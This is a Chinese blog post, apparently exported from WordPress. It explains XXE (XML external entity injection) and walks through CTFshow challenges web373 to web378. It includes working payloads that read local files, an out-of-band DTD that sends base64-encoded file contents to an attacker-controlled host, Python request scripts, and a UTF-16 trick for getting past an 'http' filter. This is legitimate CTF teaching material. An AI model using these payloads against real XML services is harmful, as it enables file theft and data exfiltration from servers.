@@ -1,0 +1,112 @@
+{
+  "title": "XXE&CTFshow XXE",
+  "date": "2025-07-23T02:10:59+08:00",
+  "lastmod": "2025-07-23T02:10:59+08:00",
+  "draft": false,
+  "url": "/2025/07/23/xxectfshow-xxe/",
+  "wordpress_id": 570,
+  "wordpress_source": "https://sun1028.top/2025/07/23/xxectfshow-xxe/",
+  "description": "XXE漏洞概述 XXE：全称为XML Enternal Entity Injection，中文名称：XML外部 […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h2 class="wp-block-heading">XXE漏洞概述</h2>
+<p class="wp-block-paragraph">XXE：全称为XML Enternal Entity Injection，中文名称：XML外部实体注入</p>
+<h3 class="wp-block-heading">XXE漏洞原理</h3>
+<p class="wp-block-paragraph"><strong>漏洞成因：解析时未对XML外部实体加以限制，导致攻击者将恶意代码注入到XML中，导致服务器加载恶意的外部实体引发文件读取，SSRF，命令执行等危害操作</strong></p>
+<p class="wp-block-paragraph">特征：在HTTP的Request报文出现一下请求报文，即表明此时是采用XML进行数据传输，就可以测试是否存在XML漏洞</p>
+<pre class="wp-block-preformatted">Content-type:text/xml application/xml</pre>
+<p class="wp-block-paragraph">XML 简单了解XML：</p>
+<p class="wp-block-paragraph">XML 指可扩展标记语言（EXtensible Markup Language） XML 是一种标记语言，很类似 HTML XML 被设计为传输和存储数据，其焦点是数据的内容 XML 被设计用来结构化、存储以及传输信息 XML 允许创作者定义自己的标签和自己的文档结构</p>
+<p class="wp-block-paragraph">语法：</p>
+<ul class="wp-block-list">
+<li>XML元素都必须有关闭标签。</li>
+<li>XML 标签对大小写敏感。</li>
+<li>XML 必须正确地嵌套。</li>
+<li>XML 文档必须有根元素。</li>
+<li>XML 的属性值须加引号。</li>
+</ul>
+<p class="wp-block-paragraph">结构：</p>
+<ul class="wp-block-list">
+<li>XML 文档声明，在文档的第一行</li>
+<li>XML 文档类型定义，即DTD，XXE 漏洞所在的地方</li>
+<li>XML 文档元素</li>
+</ul>
+<p class="wp-block-paragraph">实体引用</p>
+<p class="wp-block-paragraph">DTD</p>
+<p class="wp-block-paragraph">文档类型定义（DTD）：可以合法的XML文档构建模块，可以被声明在XML的文档中，也可以作为一个外部的引用。这里也就是XXE存在的地方</p>
+<p class="wp-block-paragraph">三种格式</p>
+<pre class="wp-block-preformatted">1.内部DTD文档<br/>&lt;!DOCTYPE 根元素[定义内容]&gt;<br/> <br/>2.外部DTD文档<br/>&lt;!DOCTYPE 根元素 SYSTEM "DTD文件路径"&gt;<br/> <br/>3.内外部DTD文档结合<br/>&lt;!DOCTYPE 根元素 SYSTEM "DTD文件路径" [定义内容]&gt;</pre>
+<p class="wp-block-paragraph">内部实体</p>
+<p class="wp-block-paragraph">基本没什么利用价值</p>
+<pre class="wp-block-preformatted">&lt;!ENTITY 实体名称 "实体的值"&gt;<br/> <br/>例如：<br/>&lt;!DOCTYPE foo [<br/>    &lt;!ELEMENT foo ANY &gt;<br/>    &lt;!ENTITY xxe "hello"&gt;<br/>]&gt;<br/>&lt;foo&gt;&amp;xxe;&lt;/foo&gt;</pre>
+<p class="wp-block-paragraph">外部实体</p>
+<pre class="wp-block-preformatted">有SYSTEM和PUBLIC两个关键字，表示实体来自本地计算机还是公共计算机，<br/>外部实体的引用可以利用如下协议<br/>file:///path/to/file.ext<br/>http://url/file.ext<br/>php://filter/read=convert.base64-encode/resource=conf.php<br/> <br/> <br/>例如:<br/>&lt;!DOCTYPE foo [<br/>    &lt;!ELEMENT foo ANY &gt;<br/>    &lt;!ENTITY  % xxe SYSTEM "http://xxx.xxx.xxx/evil.dtd" &gt;<br/>%xxe;<br/>]&gt;<br/>&lt;foo&gt;&amp;evil;&lt;/foo&gt;<br/> <br/>外部evil.dtd中的内容<br/>&lt;!ENTITY evil SYSTEM “file:///d:/1.txt” &gt;</pre>
+<p class="wp-block-paragraph">%xxe执行后会加载外部实体 evil.dtd 并执行，得到的结果会放在&lt;foo&gt;&lt;/foo&gt;中</p>
+<p class="wp-block-paragraph">XXE 和 SQL注入 的攻击方法也有一点相似，也分有回显和没有回显</p>
+<p class="wp-block-paragraph">有回显的情况可以直接在页面中看到payload的执行结果或现象，无回显的情况又称为 blind xxe（类似于布尔盲注、时间盲注），可以使用外带数据(OOB)通道提取数据</p>
+<h2 class="wp-block-heading">Web 373</h2>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>​<br/>error_reporting(0);<br/>libxml_disable_entity_loader(false);<br/>$xmlfile = file_get_contents('php://input');<br/>if(isset($xmlfile)){<br/>    $dom = new DOMDocument();<br/>    $dom-&gt;loadXML($xmlfile, LIBXML_NOENT | LIBXML_DTDLOAD);<br/>    $creds = simplexml_import_dom($dom);<br/>    $ctfshow = $creds-&gt;ctfshow;<br/>    echo $ctfshow;<br/>}<br/>highlight_file(__FILE__);  </pre>
+<p class="wp-block-paragraph"><code>libxml_disable_entity_loader()</code> 是 PHP 中的一个函数，用于启用或禁用对外部实体加载的限制</p>
+<p class="wp-block-paragraph"><code>libxml_disable_entity_loader(false)</code> 这行代码的作用就是允许 XML 解析器加载外部实体</p>
+<p class="wp-block-paragraph">那就直接外部实体注入</p>
+<h4 class="wp-block-heading">1. <code>LIBXML_NOENT</code></h4>
+<ul class="wp-block-list">
+<li><strong>作用</strong>：当使用 <code>LIBXML_NOENT</code> 标志时，PHP 的 XML 解析器会自动替换 XML 文档中的实体引用。实体引用在 XML 中用于表示特殊字符或引用外部资源，使用这个标志后，解析器会将这些实体引用替换为它们实际代表的内容。</li>
+<li><strong>示例场景</strong>：假设 XML 文档中有一个实体引用 <code>&amp;</code>，它代表字符 <code>&amp;</code>，当使用 <code>LIBXML_NOENT</code> 标志解析时，解析器会自动将 <code>&amp;</code> 替换为 <code>&amp;</code>。</li>
+</ul>
+<h4 class="wp-block-heading">2. <code>LIBXML_DTDLOAD</code></h4>
+<ul class="wp-block-list">
+<li><strong>作用</strong>：<code>LIBXML_DTDLOAD</code> 标志用于指示 XML 解析器加载外部 DTD（文档类型定义）。DTD 是一种用于定义 XML 文档结构和内容规则的文件，它可以是内部的（在 XML 文档中定义）或外部的（通过 <code>&lt;!DOCTYPE&gt;</code> 声明引用的外部文件）。使用这个标志后，解析器会尝试加载并应用外部 DTD。</li>
+<li><strong>示例场景</strong>：如果 XML 文档中有如下 <code>&lt;!DOCTYPE&gt;</code> 声明：</li>
+</ul>
+<pre class="wp-block-preformatted">&lt;!DOCTYPE root SYSTEM "example.dtd"&gt;</pre>
+<p class="wp-block-paragraph">使用 <code>LIBXML_DTDLOAD</code> 标志时，解析器会尝试从指定的位置（这里是 <code>example.dtd</code>）加载外部 DTD 文件，并根据 DTD 中的规则来验证和解析 XML 文档</p>
+<pre class="wp-block-preformatted">&lt;?xml version="1.0" encoding="utf-8"?&gt;<br/>&lt;!DOCTYPE TZY [<br/>&lt;!ENTITY tzy SYSTEM "file:///flag"&gt;<br/>]&gt;<br/>&lt;hello&gt;<br/>&lt;ctfshow&gt;&amp;tzy;&lt;/ctfshow&gt;<br/>&lt;/hello&gt;</pre>
+<h2 class="wp-block-heading">Web 374</h2>
+<p class="wp-block-paragraph">学习XXE可以参考这个文章</p>
+<pre class="wp-block-preformatted">https://xz.aliyun.com/news/2994?time__1311=eqfxBQD%3DDQIxl6zq0%3Dje0KitnhKYuD9mD&amp;u_atoken=1303b9a6fe630bb8edf6e2fcef849fdd&amp;u_asig=1a0c399f17404697186422337e0110</pre>
+<p class="wp-block-paragraph">无回显的XXE但是外部实体DTD仍然可用，使用vps</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>error_reporting(0);<br/>libxml_disable_entity_loader(false);<br/>$xmlfile = file_get_contents('php://input');<br/>if(isset($xmlfile)){<br/>    $dom = new DOMDocument();<br/>    $dom-&gt;loadXML($xmlfile, LIBXML_NOENT | LIBXML_DTDLOAD);<br/>}<br/>highlight_file(__FILE__);    </pre>
+<p class="wp-block-paragraph">记得起python服务，使得可以访问到你的<code>dtd</code>文件</p>
+<p class="wp-block-paragraph"><code>1.dtd</code></p>
+<pre class="wp-block-preformatted">&lt;!ENTITY % payload "&lt;!ENTITY send SYSTEM 'http://your-ip:2333/?flag=%file;'&gt;"&gt;<br/>%payload;</pre>
+<p class="wp-block-paragraph">脚本：</p>
+<pre class="wp-block-preformatted">import requests<br/>​<br/>url = 'http://5c286ef0-0ba8-4bcc-978a-f7d7537e9d00.challenge.ctf.show/'<br/>payload = '''&lt;?xml version="1.0"?&gt;<br/>&lt;!DOCTYPE data [<br/>  &lt;!ENTITY % file SYSTEM "php://filter/read=convert.base64-encode/resource=/flag"&gt;<br/>  &lt;!ENTITY % dtd SYSTEM "http://your-ip/1.dtd"&gt;<br/>  %dtd;<br/>]&gt;<br/>&lt;data&gt;&amp;send;&lt;/data&gt;<br/>'''<br/>​<br/>headers = {'Content-Type': 'application/xml'}<br/>res = requests.post(url, data=payload, headers=headers)<br/>print(res.text)</pre>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/07/image-20250723003330050.png"><img alt="" class="wp-image-572" data-original="/wp-content/uploads/2025/07/image-20250723003330050.png" decoding="async" height="111" loading="lazy" sizes="auto, (max-width: 600px) 100vw, 600px" src="/wp-content/uploads/2025/07/image-20250723003330050.png" width="600"/></div></figure>
+<h1 class="wp-block-heading">web375</h1>
+<p class="wp-block-paragraph">源码</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>​<br/>error_reporting(0);<br/>libxml_disable_entity_loader(false);<br/>$xmlfile = file_get_contents('php://input');<br/>if(preg_match('/&lt;\?xml version="1\.0"/', $xmlfile)){<br/>    die('error');<br/>}<br/>if(isset($xmlfile)){<br/>    $dom = new DOMDocument();<br/>    $dom-&gt;loadXML($xmlfile, LIBXML_NOENT | LIBXML_DTDLOAD);<br/>}<br/>highlight_file(__FILE__);    <br/>​</pre>
+<p class="wp-block-paragraph">多加了个过滤<code>xml version="1\.0"</code></p>
+<p class="wp-block-paragraph">这个声明不加也可以其实</p>
+<p class="wp-block-paragraph">上题的payload照用，将声明去除即可</p>
+<pre class="wp-block-preformatted">import requests<br/>​<br/>url = 'http://faa76841-8831-44d2-b519-0ffe660de9f0.challenge.ctf.show/'<br/>payload = '''<br/>&lt;!DOCTYPE data [<br/>  &lt;!ENTITY % file SYSTEM "php://filter/read=convert.base64-encode/resource=/flag"&gt;<br/>  &lt;!ENTITY % dtd SYSTEM "http://ip/1.dtd"&gt;<br/>  %dtd;<br/>]&gt;<br/>&lt;data&gt;&amp;send;&lt;/data&gt;<br/>'''<br/>​<br/>headers = {'Content-Type': 'application/xml'}<br/>res = requests.post(url, data=payload, headers=headers)<br/>print(res.text)<br/>​</pre>
+<h1 class="wp-block-heading">web376</h1>
+<p class="wp-block-paragraph">源码</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>​<br/>error_reporting(0);<br/>libxml_disable_entity_loader(false);<br/>$xmlfile = file_get_contents('php://input');<br/>if(preg_match('/&lt;\?xml version="1\.0"/i', $xmlfile)){<br/>    die('error');<br/>}<br/>if(isset($xmlfile)){<br/>    $dom = new DOMDocument();<br/>    $dom-&gt;loadXML($xmlfile, LIBXML_NOENT | LIBXML_DTDLOAD);<br/>}<br/>highlight_file(__FILE__);    <br/>​</pre>
+<p class="wp-block-paragraph">和上一题有点不一样就在开启了大小写过滤，不影响</p>
+<pre class="wp-block-preformatted">import requests<br/>​<br/>url = 'http://faa76841-8831-44d2-b519-0ffe660de9f0.challenge.ctf.show/'<br/>payload = '''<br/>&lt;!DOCTYPE data [<br/>  &lt;!ENTITY % file SYSTEM "php://filter/read=convert.base64-encode/resource=/flag"&gt;<br/>  &lt;!ENTITY % dtd SYSTEM "http://ip/1.dtd"&gt;<br/>  %dtd;<br/>]&gt;<br/>&lt;data&gt;&amp;send;&lt;/data&gt;<br/>'''<br/>​<br/>headers = {'Content-Type': 'application/xml'}<br/>res = requests.post(url, data=payload, headers=headers)<br/>print(res.text)</pre>
+<h1 class="wp-block-heading">web377</h1>
+<p class="wp-block-paragraph">源码</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>/*<br/># -*- coding: utf-8 -*-<br/># @Author: h1xa<br/># @Date:   2021-01-07 12:59:52<br/># @Last Modified by:   h1xa<br/># @Last Modified time: 2021-01-07 15:26:55<br/># @email: h1xa@ctfer.com<br/># @link: https://ctfer.com<br/>​<br/>*/<br/>​<br/>error_reporting(0);<br/>libxml_disable_entity_loader(false);<br/>$xmlfile = file_get_contents('php://input');<br/>if(preg_match('/&lt;\?xml version="1\.0"|http/i', $xmlfile)){<br/>    die('error');<br/>}<br/>if(isset($xmlfile)){<br/>    $dom = new DOMDocument();<br/>    $dom-&gt;loadXML($xmlfile, LIBXML_NOENT | LIBXML_DTDLOAD);<br/>}<br/>highlight_file(__FILE__);    <br/>​</pre>
+<p class="wp-block-paragraph">看到多过滤了http</p>
+<p class="wp-block-paragraph">利用编码绕过</p>
+<p class="wp-block-paragraph">从官方文档可以看到</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/07/image-20250723010237960-1024x432.png"><img alt="" class="wp-image-571" data-original="/wp-content/uploads/2025/07/image-20250723010237960-1024x432.png" decoding="async" height="432" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/07/image-20250723010237960-1024x432.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">XML 文档不仅可以使用 UTF-8，还支持：</p>
+<ul class="wp-block-list">
+<li>UTF-16（BE / LE）</li>
+<li>UTF-32（BE / LE / unusual forms 2143、3412）</li>
+<li>EBCDIC（如 IBM037）</li>
+</ul>
+<pre class="wp-block-preformatted">import requests<br/>​<br/>url = 'http://c8ef9452-c445-44b8-85d5-39d07b7ce4d4.challenge.ctf.show/'<br/>payload = '''<br/>&lt;!DOCTYPE data [<br/>  &lt;!ENTITY % file SYSTEM "php://filter/read=convert.base64-encode/resource=/flag"&gt;<br/>  &lt;!ENTITY % dtd SYSTEM "http://38.55.99.179/1.dtd"&gt;<br/>  %dtd;<br/>]&gt;<br/>&lt;data&gt;&amp;send;&lt;/data&gt;<br/>'''<br/>​<br/>headers = {'Content-Type': 'application/xml'}<br/>res = requests.post(url, data=payload.encode('utf-16'), headers=headers)<br/>print(res.text)</pre>
+<h1 class="wp-block-heading">web378</h1>
+<p class="wp-block-paragraph">查看源代码</p>
+<pre class="wp-block-preformatted">function doLogin(){<br/>    var username = $("#username").val();<br/>    var password = $("#password").val();<br/>    if(username == "" || password == ""){<br/>        alert("Please enter the username and password!");<br/>        return;<br/>    }<br/>    <br/>    var data = "&lt;user&gt;&lt;username&gt;" + username + "&lt;/username&gt;&lt;password&gt;" + password + "&lt;/password&gt;&lt;/user&gt;"; <br/>    $.ajax({<br/>        type: "POST",<br/>        url: "doLogin",<br/>        contentType: "application/xml;charset=utf-8",<br/>        data: data,<br/>        dataType: "xml",<br/>        anysc: false,<br/>        success: function (result) {<br/>            var code = result.getElementsByTagName("code")[0].childNodes[0].nodeValue;<br/>            var msg = result.getElementsByTagName("msg")[0].childNodes[0].nodeValue;<br/>            if(code == "0"){<br/>                $(".msg").text(msg + " login fail!");<br/>            }else if(code == "1"){<br/>                $(".msg").text(msg + " login success!");<br/>            }else{<br/>                $(".msg").text("error:" + msg);<br/>            }<br/>        },<br/>        error: function (XMLHttpRequest,textStatus,errorThrown) {<br/>            $(".msg").text(errorThrown + ':' + textStatus);<br/>        }<br/>    }); <br/>}</pre>
+<p class="wp-block-paragraph">可以看到构造一个 XML 格式的数据，通过<code>/doLogin</code></p>
+<p class="wp-block-paragraph">直接构造，读文件在username处</p>
+<pre class="wp-block-preformatted">&lt;!DOCTYPE payload [<br/>&lt;!ENTITY xxe SYSTEM "file:///flag"&gt;<br/>]&gt;<br/>&lt;user&gt;&lt;username&gt;&amp;sun;&lt;/username&gt;&lt;password&gt;123&lt;/password&gt;&lt;/user&gt;</pre>
+
